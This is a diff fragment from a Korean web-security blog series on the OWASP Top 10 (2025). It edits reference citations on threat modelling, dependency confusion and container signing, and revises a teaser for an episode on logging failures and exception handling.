-- Microsoft. *The STRIDE Threat Model*. https://learn.microsoft.com/en-us/azure/security/develop/threat-modeling-tool-threats
+- Microsoft. *Microsoft Threat Modeling Tool threats*. https://learn.microsoft.com/en-us/azure/security/develop/threat-modeling-tool-threats
 - Birsan, A. (2021). *Dependency Confusion: How I Hacked Into Apple, Microsoft and Dozens of Other Companies*. https://medium.com/@alex.birsan/dependency-confusion-4a5d60fec610
-- Sigstore. *Cosign — Container Signing*. https://docs.sigstore.dev/cosign/
+- Sigstore. *Cosign* (Container Signing). https://docs.sigstore.dev/cosign/
 
 ---
 
@@ -585,4 +586,4 @@ A03과 A06은 다른 카테고리들과 자주 연쇄됩니다.
 
 > [ep.05 - 운영의 관측과 탄력성](/web-security-owasp-2025-ep-05/)
 
-지금까지 5편이 "사고를 막는" 이야기였다면 마지막 편은 **"사고가 일어났을 때 빨리 알고 안전하게 멈추기"** 입니다. Logging & Alerting Failures(A09)와 2025년판 신규 카테고리 Mishandling of Exceptional Conditions(A10)를 다룹니다. 무엇을 로깅해야 하고 무엇을 로깅하면 안 되는지, Fail Closed의 의미, Circuit Breaker, 그리고 Chaos Engineering의 보안적 의미까지.
+지금까지 5편이 "사고를 막는" 이야기였다면 마지막 편은 **"사고가 일어났을 때 빨리 알고 안전하게 멈추기"** 입니다. Security Logging and Alerting Failures(A09)와 2025년판 신규 카테고리 Mishandling of Exceptional Conditions(A10)를 다룹니다. 무엇을 로깅해야 하고 무엇을 로깅하면 안 되는지, Fail Closed의 의미, Circuit Breaker, 그리고 Chaos Engineering의 보안적 의미까지 살펴봅니다.
